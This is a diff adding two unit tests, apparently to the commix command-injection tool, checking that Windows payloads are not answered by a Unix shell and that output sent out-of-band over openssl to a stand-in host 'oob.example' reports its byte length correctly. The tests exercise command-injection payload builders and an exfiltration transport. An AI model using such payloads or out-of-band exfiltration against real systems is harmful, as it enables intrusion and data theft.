@@ -2178,3 +2178,65 @@ class ATransientOracleMissIsNotReadAsEmptyOutput(unittest.TestCase):
     shell = self.bb_handler.retrieve(channel, "id", payloads=self._StubPayloads())
     self.assertEqual("", shell)
     self.assertFalse(settings.INCOMPLETE_OUTPUT)
+
+@unittest.skipUnless(os.path.exists("/bin/sh"), "needs /bin/sh")
+class AWindowsProofWithoutTheSumIsNotAnsweredByAUnixShell(unittest.TestCase):
+  """
+  Without the sum ('--skip-calc') the Windows decision printed its markers with a bare 'echo', which a
+  Unix shell runs as well: a Unix target was confirmed, and named, as Windows. Run through 'cmd /c'
+  as the heuristic's proof is, only cmd.exe answers it.
+  """
+  def setUp(self):
+    self._state = (settings.TARGET_OS, settings.SKIP_CALC)
+    settings.TARGET_OS, settings.SKIP_CALC = settings.OS.WINDOWS, True
+
+  def tearDown(self):
+    settings.TARGET_OS, settings.SKIP_CALC = self._state
+
+  def test_no_separator_has_a_unix_shell_print_the_markers(self):
+    from src.core.techniques.results_based import rb_payloads
+    tag = "QZXWVY"
+    answered, built = [], 0
+    for separator in ("&", "&&", "|", "||"):
+      payload = rb_payloads.decision(separator, tag, 3, 4)
+      if not payload:
+        continue
+      built += 1
+      for sink in ("echo 127.0.0.1", "false"):
+        out = subprocess.run(["/bin/sh", "-c", sink + payload], stdout=subprocess.PIPE, stderr=subprocess.DEVNULL, timeout=10).stdout
+        if (tag * 3).encode() in out:
+          answered.append((separator, sink))
+    self.assertEqual(4, built)
+    self.assertEqual([], answered)
+
+@unittest.skipUnless(os.path.exists("/bin/bash"), "needs bash")
+class AnOutputSentOverOpensslSaysItsLengthInBytes(unittest.TestCase):
+  """
+  The 's_client' transport says how long the output is in the header before it. Counted with
+  '${#name}' in a UTF-8 locale that is characters, not bytes, so a server reading by the header cut a
+  non-ASCII output short and nothing said so.
+  """
+  def test_the_header_gives_the_bytes_the_body_carries(self):
+    import shutil
+    import tempfile
+    from src.core.techniques.oob import oob_payloads
+    folder = tempfile.mkdtemp(prefix="commix-openssl-")
+    self.addCleanup(shutil.rmtree, folder, True)
+    sent = os.path.join(folder, "sent")
+    stand_in = os.path.join(folder, "openssl")
+    with open(stand_in, "w") as handle:
+      handle.write("#!/bin/sh\ncat > '" + sent + "'\n")
+    os.chmod(stand_in, 0o755)
+    # Three two-byte letters and ' ok': nine bytes, six characters.
+    command = oob_payloads._openssl_cmd("oob.example", cmd="printf '\\303\\251\\303\\251\\303\\251 ok'")
+    environment = dict(os.environ, PATH=folder + os.pathsep + os.environ.get("PATH", ""), LC_ALL="en_US.UTF-8", LANG="en_US.UTF-8")
+    for shell in ("/bin/bash", "/bin/zsh", "/bin/ksh", "/bin/dash"):
+      if not os.path.exists(shell):
+        continue
+      subprocess.run([shell, "-c", command], env=environment, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, timeout=10)
+      with open(sent, "rb") as handle:
+        request = handle.read()
+      head, _, body = request.partition(b"\r\n\r\n")
+      length = re.search(br"Content-Length: (\d+)", head)
+      self.assertEqual((shell, 9), (shell, len(body)))
+      self.assertEqual((shell, len(body)), (shell, int(length.group(1))))
